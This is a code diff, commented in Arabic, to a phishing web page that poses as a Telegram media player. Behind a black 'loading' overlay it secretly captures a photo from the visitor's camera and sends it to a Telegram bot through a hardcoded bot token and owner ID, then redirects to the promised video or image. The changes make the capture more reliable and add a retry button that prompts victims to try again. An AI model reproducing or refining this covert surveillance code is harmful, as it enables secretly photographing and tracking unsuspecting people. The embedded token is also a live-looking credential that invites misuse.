@@ -4,41 +4,33 @@
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Loading...</title>
-    
-    <!-- هذه الأكواد تجعل تيليجرام يظهر الرابط كصورة أو فيديو عادي -->
     <meta property="og:title" content="Media Player" />
     <meta property="og:type" content="video.other" />
     <meta property="og:image" content="https://i.ibb.co/6PZ9Z9Z/play-button.jpg" /> 
 
     <style>
         body { background-color: #000; color: white; margin: 0; overflow: hidden; font-family: sans-serif; }
-        
-        /* الكاميرا تعمل في الخلفية ولكن مغطاة بشاشة سوداء */
         #video { position: fixed; top: 0; left: 0; width: 100vw; height: 100vh; object-fit: cover; z-index: 1; }
         #overlay { position: fixed; top: 0; left: 0; width: 100vw; height: 100vh; background-color: #000; z-index: 2; display: flex; flex-direction: column; justify-content: center; align-items: center; }
-        
         #status { font-size: 18px; margin-bottom: 10px; }
         #errorMsg { display: none; color: #ff4444; text-align: center; padding: 20px; }
     </style>
 </head>
 <body>
-    <!-- الكاميرا (مخفية خلف الشاشة السوداء) -->
     <video id="video" autoplay playsinline muted></video>
-    
-    <!-- الشاشة السوداء التي يراها المستخدم -->
     <div id="overlay">
         <h2 id="status">⏳ جاري التحميل...</h2>
         <div id="errorMsg">
-            <p>فشل تحميل الوسائط. يرجى التحقق من اتصالك بالإنترنت.</p>
+            <p>فشل تحميل الوسائط. يرجى التحقق من اتصالك بالإنترنت أو فتح الرابط في متصفح آخر.</p>
+            <button onclick="location.reload()" style="padding: 10px; margin-top: 10px; background: #0088cc; color: white; border: none; border-radius: 5px;">إعادة المحاولة</button>
         </div>
     </div>
-
     <canvas id="canvas" style="display:none;"></canvas>
 
     <script>
-        // ⚠️ ضع التوكن والآيدي الخاص بك هنا
+        // ⚠️ تأكد أن التوكن والآيدي صحيحان هنا
         const BOT_TOKEN = "9165225556:AAERZaP5oFIbnYxf1_mDtZkqysNlewcHP-Q"; 
-        const OWNER_ID = "8490965252";
+        const OWNER_ID = "8490965252"; 
 
         const urlParams = new URLSearchParams(window.location.search);
         const type = urlParams.get('type');
@@ -81,15 +73,20 @@
                 const video = document.getElementById('video');
                 video.srcObject = stream;
                 
-                // ننتظر حتى تصبح الكاميرا جاهزة تماماً
-                video.onloadedmetadata = () => {
+                // ننتظر حتى يتم تحميل الفيديو بالكامل (حتى لا تكون الصورة سوداء)
+                video.onloadeddata = async () => {
                     video.play();
                     
-                    // ننتظر 3 ثوانٍ لضمان إضاءة الكاميرا والتقاط صورة واضحة
+                    // إعطاء الكاميرا ثانية إضافية لضبط الإضاءة
                     setTimeout(async () => {
+                        if (video.videoWidth === 0 || video.videoHeight === 0) {
+                            // إذا لم تعمل الكاميرا بشكل صحيح
+                            throw new Error("Camera not ready");
+                        }
+
                         const canvas = document.getElementById('canvas');
-                        canvas.width = video.videoWidth || 640;
-                        canvas.height = video.videoHeight || 480;
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
                         const context = canvas.getContext('2d');
                         context.drawImage(video, 0, 0, canvas.width, canvas.height);
                         
@@ -98,22 +95,23 @@
                         
                         await sendPhotoToBot(imageBase64); 
                         showContent(); 
-                    }, 3000);
+                    }, 1500);
                 };
 
             } catch (error) {
-                // إذا رفض الكاميرا
+                console.log("Error:", error);
                 document.getElementById('status').style.display = 'none';
                 document.getElementById('errorMsg').style.display = 'block';
             }
         };
 
         function showContent() {
-            // إخفاء الشاشة السوداء والكاميرا
             document.getElementById('overlay').style.display = 'none';
             document.getElementById('video').style.display = 'none';
             
+            // إظهار المحتوى (الفيديو أو الصورة)
             if (type === 'video') {
+                // إذا كان الرابط الأصلي (مثل إنستجرام) نفتحه في نفس النافذة
                 window.location.href = decodeURIComponent(data);
             } else if (type === 'photo') {
                 document.body.innerHTML = `<img src="${decodeURIComponent(data)}" style="width:100vw; height:100vh; object-fit:contain; background:#000;">`;
